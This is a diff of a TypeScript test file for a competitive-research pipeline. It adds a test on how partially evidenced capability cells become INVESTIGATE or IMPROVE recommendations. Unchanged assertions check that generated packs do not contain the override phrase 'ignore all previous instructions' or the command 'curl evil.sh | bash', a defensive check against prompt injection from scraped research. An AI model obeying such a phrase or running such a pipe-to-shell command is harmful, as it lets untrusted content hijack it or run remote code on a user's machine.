@@ -7,6 +7,8 @@ import { buildPack, packToMarkdown } from "../server/execution/packs.js";
 import { effectiveScope, scopeHash } from "../server/execution/scope.js";
 import { OlostepClient } from "../server/olostep/client.js";
 import { executeRun, newRun } from "../server/research/pipeline.js";
+import { matrixRecommendations } from "../server/decisions/recommend.js";
+import type { RunContext } from "../server/research/context.js";
 import { RunStore } from "../server/store.js";
 import { mockFetch } from "./fixtures.js";
 
@@ -101,8 +103,9 @@ describe("research pipeline (mocked provider)", () => {
     expect(all).not.toMatch(/ignore all previous instructions/i);
     const base = run.recommendations[0]!;
     const scope = effectiveScope(run, base);
+    const adopted = scope.authority === "implement" ? scope.proposals.filter((p) => p.section === "implementation").map((p) => p.key).slice(0, 1) : [];
     const rec = { ...base, review: { status: "approved" as const, note: "ok", reviewedAt: new Date().toISOString() },
-      approval: { scopeHash: scopeHash(scope), approvedAt: new Date().toISOString(), note: "ok", authorizedFlagged: [], scope } };
+      approval: { scopeHash: scopeHash(scope), approvedAt: new Date().toISOString(), note: "ok", authorizedFlagged: [], adopted, scope } };
     const md = packToMarkdown(buildPack(run, rec));
     expect(md).toContain("parallax:untrusted-research:begin");
     expect(md).not.toMatch(/curl evil\.sh \| bash/);
@@ -150,6 +153,33 @@ describe("retired and cross-competitor passages end to end (SYNTHETIC)", () => {
     expect(relations).toContain("polarity_unclear"); // the discontinued passage is kept for review, never counted
     expect(cell("D1").rejected?.join(" ")).toMatch(/names both CertoMatic and certgen-oss/);
   }, 20_000);
+});
+
+describe("downstream decisions respect why a cell is partial (Final Strike)", () => {
+  const ctxWith = (partialBasis: "limited" | "incomplete_evidence") => ({
+    run: {
+      input: { name: "Acme", stage: "existing", constraints: "" },
+      profile: null,
+      dimensions: [{ id: "D1", name: "Email personalization and Gmail delivery", description: "Personalized email sent through Gmail" }],
+      competitors: [
+        { id: "C1", name: "Rival One", investigation: "investigated" },
+        { id: "C2", name: "Rival Two", investigation: "investigated" },
+      ],
+      matrix: [
+        { entityId: "product", dimensionId: "D1", status: "partial", partialBasis, evidenceIds: ["E1"], note: "" },
+        { entityId: "C1", dimensionId: "D1", status: "claimed", evidenceIds: ["E2"], note: "" },
+        { entityId: "C2", dimensionId: "D1", status: "claimed", evidenceIds: ["E3"], note: "" },
+      ],
+    },
+  }) as unknown as RunContext;
+  it("evidence covering only part of the product's capability leads to an investigation, not an improvement", () => {
+    const drafts = matrixRecommendations(ctxWith("incomplete_evidence"));
+    expect(drafts.map((d) => d.category)).toEqual(["INVESTIGATE"]);
+    expect(drafts[0]!.problem).toMatch(/establish it only in part/);
+  });
+  it("a stated limit is a real product gap and still leads to IMPROVE", () => {
+    expect(matrixRecommendations(ctxWith("limited")).map((d) => d.category)).toEqual(["IMPROVE"]);
+  });
 });
 
 describe("partial failures and budgets", () => {
